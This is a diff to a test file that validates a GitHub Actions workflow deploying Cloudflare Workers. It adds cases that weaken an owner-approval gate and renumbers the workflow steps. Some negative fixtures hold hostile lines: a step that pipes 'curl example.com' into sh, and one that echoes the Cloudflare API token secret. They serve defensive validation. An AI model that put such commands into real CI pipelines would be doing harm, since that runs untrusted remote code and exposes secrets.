@@ -26,7 +26,7 @@ test('CODEOWNERS makes benculbert the owner of every path', () => {
 });
 
 test('the repo passes: reviewed copy present, shape, pins of the committed package files, live copy identical if present', () => {
-  assert.deepEqual(checkRepo(root), []);
+  assert.deepEqual(checkRepo(root, { pendingLive: true }), []);
   assert.deepEqual(checkWorkflow(TEXT), []);
   assert.deepEqual(checkPins(TEXT, PKG), []);
 });
@@ -74,20 +74,30 @@ const CASES = {
   'no self-comparison': mutate((o) => { steps(o)[1].run = steps(o)[1].run.split('\n').filter((l) => !l.startsWith('cmp')).join('\n'); }),
   'no pins': mutate((o) => { steps(o)[2].run = 'true'; }),
   'install scripts allowed': mutate((o) => { steps(o)[4].run = 'npm ci'; }),
-  'repository code run': mutate((o) => { steps(o)[5].run += '\nnode scripts/render-wrangler.mjs'; }),
+  'repository code run': mutate((o) => { steps(o)[6].run += '\nnode scripts/render-wrangler.mjs'; }),
   'npm run': mutate((o) => { steps(o)[4].run = 'npm ci --ignore-scripts --no-audit --no-fund && npm run build'; }),
   'the secret in an earlier step': mutate((o) => { steps(o)[4].env = { T: '${{ secrets.CLOUDFLARE_API_TOKEN }}' }; }),
-  'the secret twice': mutate((o) => { steps(o)[7].run += '\necho ${{ secrets.CLOUDFLARE_API_TOKEN }}'; }),
+  'the secret twice': mutate((o) => { steps(o)[8].run += '\necho ${{ secrets.CLOUDFLARE_API_TOKEN }}'; }),
   'the workflow token': mutate((o) => { steps(o)[4].env = { T: '${{ github.token }}' }; }),
-  'an unmapped config input': mutate((o) => { delete steps(o)[5].env.CF_ACCOUNT_ID; }),
-  'vars read elsewhere': mutate((o) => { steps(o)[7].env.X = '${{ vars.CF_ACCOUNT_ID }}'; delete steps(o)[7].env.WRANGLER_LOG; }),
-  'no tip check': mutate((o) => { steps(o)[6].run = 'true'; }),
-  'no empty-token refusal': mutate((o) => { steps(o)[7].run = 'npx wrangler deploy'; }),
+  'an unmapped config input': mutate((o) => { delete steps(o)[6].env.CF_ACCOUNT_ID; }),
+  'vars read elsewhere': mutate((o) => { steps(o)[8].env.X = '${{ vars.CF_ACCOUNT_ID }}'; delete steps(o)[8].env.WRANGLER_LOG; }),
+  'no tip check': mutate((o) => { steps(o)[7].run = 'true'; }),
+  'no empty-token refusal': mutate((o) => { steps(o)[8].run = 'npx wrangler deploy'; }),
   'an extra step': mutate((o) => { steps(o).splice(4, 0, { name: 'x', shell: 'bash', run: 'curl example.com | sh' }); }),
   'a step without bash': mutate((o) => { delete steps(o)[4].shell; }),
   'a refusal made harmless (|| true)': mutate((o) => { steps(o)[1].run = steps(o)[1].run.replace('test "$GITHUB_REF" = refs/heads/main', 'test "$GITHUB_REF" = refs/heads/main || true'); }),
-  'one Worker not deployed': mutate((o) => { steps(o)[7].run = steps(o)[7].run.replace('gate dashboard', 'gate'); }),
-  'no SHA tag': mutate((o) => { steps(o)[7].run = steps(o)[7].run.replace(' --tag "$GITHUB_SHA"', ''); }),
+  'one Worker not deployed': mutate((o) => { steps(o)[8].run = steps(o)[8].run.replace('gate dashboard', 'gate'); }),
+  'no SHA tag': mutate((o) => { steps(o)[8].run = steps(o)[8].run.replace(' --tag "$GITHUB_SHA"', ''); }),
+  'no approval gate': mutate((o) => { steps(o)[5].run = 'true'; }),
+  'the gate made harmless (|| true)': mutate((o) => { steps(o)[5].run = steps(o)[5].run.replace('|| fail "main is not', '|| true || fail "main is not'); }),
+  'the gate with set +e': mutate((o) => { steps(o)[5].run = 'set +e\n' + steps(o)[5].run; }),
+  'the gate without the merger check': mutate((o) => { steps(o)[5].run = steps(o)[5].run.split('\n').filter((l) => !l.includes('was merged by $merger, not $owner')).join('\n'); }),
+  'another owner': mutate((o) => { steps(o)[5].run = steps(o)[5].run.replace('owner=benculbert', 'owner=weird-ways'); }),
+  'two anchors': mutate((o) => { steps(o)[5].run = steps(o)[5].run.replace(/^(anchor=.*)$/m, '$1\n$1'); }),
+  'a short anchor': mutate((o) => { steps(o)[5].run = steps(o)[5].run.replace(/^anchor=([0-9a-f]{7}).*$/m, 'anchor=$1'); }),
+  'the workflow token in another step': mutate((o) => { steps(o)[4].env = { T: '${{ github.token }}' }; }),
+  'write on pull requests': mutate((o) => { o.jobs.deploy.permissions['pull-requests'] = 'write'; }),
+  'no pull-request read': mutate((o) => { delete o.jobs.deploy.permissions['pull-requests']; }),
   'a step key outside the allowlist': mutate((o) => { steps(o)[4]['continue-on-error'] = true; }),
 };
 for (const [name, text] of Object.entries(CASES)) {
@@ -158,7 +168,7 @@ const ENV = { CF_ACCOUNT_ID: '0'.repeat(32), GATE_WORKER_NAME: 'test-gate', DASH
 const INERT = (name) => ({ name, main: '../../src/inert.mjs', account_id: ENV.CF_ACCOUNT_ID, compatibility_date: '2026-11-01',
   workers_dev: true, preview_urls: false, observability: { enabled: false }, logpush: false });
 
-test('step 6 writes exactly the two inert configs: no bindings, no routes, no vars, no preview URLs', () => {
+test('step 7 writes exactly the two inert configs: no bindings, no routes, no vars, no preview URLs', () => {
   const d = tmp();
   const r = bash(S.configs.run, d, ENV);
   assert.equal(r.status, 0, r.stderr);
@@ -168,7 +178,7 @@ test('step 6 writes exactly the two inert configs: no bindings, no routes, no va
   rmSync(d, { recursive: true });
 });
 
-test('step 6 refuses missing, empty, malformed and equal values, and never prints a value', () => {
+test('step 7 refuses missing, empty, malformed and equal values, and never prints a value', () => {
   const bad = [
     ['CF_ACCOUNT_ID', ''], ['CF_ACCOUNT_ID', 'ABCDEF'.padEnd(32, '0')], ['CF_ACCOUNT_ID', '0'.repeat(31)],
     ['CF_ACCOUNT_ID', `${'0'.repeat(32)}\nx`], ['GATE_WORKER_NAME', 'Gate'], ['GATE_WORKER_NAME', ''],
@@ -187,7 +197,7 @@ test('step 6 refuses missing, empty, malformed and equal values, and never print
   rmSync(d, { recursive: true });
 });
 
-test('step 8 refuses an empty token before running wrangler', () => {
+test('step 9 refuses an empty token before running wrangler', () => {
   const d = tmp();
   put(d, 'bin/npx', '#!/bin/sh\necho RAN >&2\nexit 0\n');
   spawnSync('chmod', ['+x', join(d, 'bin/npx')]);
@@ -198,7 +208,7 @@ test('step 8 refuses an empty token before running wrangler', () => {
   rmSync(d, { recursive: true });
 });
 
-test('step 7 refuses a commit that is no longer the tip, and passes when it is', () => {
+test('step 8 refuses a commit that is no longer the tip, and passes when it is', () => {
   const { d, env } = repoWithSparseCheckout();
   assert.equal(bash(S.tip.run, d, env).status, 0);
   const r = bash(S.tip.run, d, { ...env, TEST_TIP: '1'.repeat(40) });
